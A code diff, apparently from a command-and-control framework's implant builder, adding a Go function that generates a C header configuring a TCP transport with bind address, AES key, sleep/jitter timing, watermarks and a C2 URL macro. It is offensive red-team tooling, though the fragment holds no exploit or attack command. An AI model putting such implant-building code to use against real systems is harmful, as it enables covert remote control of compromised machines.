@@ -247,6 +247,31 @@ func generateSleepmaskH(bofBytes []byte) []byte {
 	return buf.Bytes()
 }
 
+func generateTcpConfigH(bindHost string, port string, key []byte, sleepMs uint32, jitterPct uint32, watermark uint32, listenerWatermark uint32, gateAPIs []string) []byte {
+	if len(key) != 16 {
+		panic(fmt.Sprintf("generateTcpConfigH: key must be 16 bytes, got %d", len(key)))
+	}
+
+	var buf bytes.Buffer
+	writeConfigPreamble(&buf, configPreamble{
+		transport: "TCP",
+		summary: []string{
+			fmt.Sprintf("Bind:      %s:%s", bindHost, port),
+			fmt.Sprintf("AES Key:   %x", key),
+			fmt.Sprintf("Sleep:     %d ms   Jitter: %d%%", sleepMs, jitterPct),
+		},
+		key: key, sleepMs: sleepMs, jitterPct: jitterPct,
+		watermark: watermark, listenerWatermark: listenerWatermark, gateAPIs: gateAPIs,
+	})
+
+	// C2Url for TCP is "host:port" — Tcp.c splits on ':' to get bind address and port
+	c2url := bindHost + ":" + port
+	writeCharWriteMacro(&buf, "NAX_C2_URL_WRITE", c2url, 8, false)
+	buf.WriteString("\n")
+
+	return buf.Bytes()
+}
+
 func generateBlobConfigH(baseURL, sasToken string, key []byte, sleepMs uint32, jitterPct uint32, pollIntervalMs uint32, pollAttempts uint32, watermark uint32, listenerWatermark uint32, gateAPIs []string) []byte {
 	if len(key) != 16 {
 		panic(fmt.Sprintf("generateBlobConfigH: key must be 16 bytes, got %d", len(key)))
